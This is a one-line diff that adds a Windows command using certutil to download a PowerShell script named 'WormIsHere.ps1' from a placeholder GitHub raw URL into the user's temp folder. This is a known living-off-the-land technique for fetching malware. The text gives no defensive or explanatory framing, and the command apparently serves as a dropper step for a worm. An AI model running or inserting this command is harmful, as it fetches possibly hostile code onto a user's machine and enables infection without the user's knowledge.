@@ -1,0 +1,1 @@
+certutil -urlcache -split -f https://raw.githubusercontent.com/USER/REPO/main/WormIsHere.ps1 "%TEMP%\wi.ps1"
